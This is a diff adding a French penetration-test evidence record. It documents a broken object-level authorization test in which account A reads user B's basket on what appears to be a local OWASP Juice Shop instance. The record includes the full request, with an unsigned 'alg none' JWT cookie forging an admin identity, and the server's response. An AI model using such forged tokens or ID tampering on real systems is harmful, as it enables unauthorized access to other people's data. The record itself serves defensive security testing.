@@ -1,0 +1,34 @@
+=== PREUVE T05 — BOLA panier d'un autre utilisateur ===
+Date (UTC)   : 2026-12-02T18:43:54Z
+Cible        : http://127.0.0.1:3000
+Compte       : A
+Outil        : script Python (requests) — à rejouer dans Caido Replay / Burp Repeater
+Référentiel  : A01:2025 Broken Access Control / API1:2023 BOLA
+Observation  : A lit le panier de B (id=8)
+Verdict      : VULNÉRABLE
+
+--- REQUÊTE ---
+GET http://127.0.0.1:3000/rest/basket/8 HTTP/1.1
+User-Agent: python-requests/2.33.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGci…[TRONQUÉ]
+Cookie: token=eyJhbGciOiAibm9uZSIsICJ0eXAiOiAiSldUIn0.eyJkYXRhIjogeyJpZCI6IDEsICJlbWFpbCI6ICJhZG1pbkBqdWljZS1zaC5vcCIsICJyb2xlIjogImFkbWluIn0sICJpYXQiOiAxNzk2MjM3MDM0LCAiZXhwIjogMTc5NjI0MDYzNH0.
+
+--- RÉPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 748
+ETag: W/"2ec-LMCQSY4+dMk4aX9TmFBCcAPOs2U"
+Vary: Accept-Encoding
+Date: Wed, 02 Dec 2026 18:43:54 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"status":"success","data":{"id":8,"coupon":null,"UserId":28,"createdAt":"2026-12-02T18:43:53.902Z","updatedAt":"2026-12-02T18:43:53.902Z","Products":[{"id":1,"name":"Apple Juice (1000ml)","description":"The all-time classic.","price":1.99,"deluxePrice":0.99,"image":"apple_juice.jpg","alternateImages":[{"file":"apple_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"apple_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"apple_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-12-02T18:39:21.156Z","updatedAt":"2026-12-02T18:39:21.156Z","deletedAt":null,"BasketItem":{"ProductId":1,"BasketId":8,"id":10,"quantity":1,"createdAt":"2026-12-02T18:43:54.499Z","updatedAt":"2026-12-02T18:43:54.499Z"}}]}}
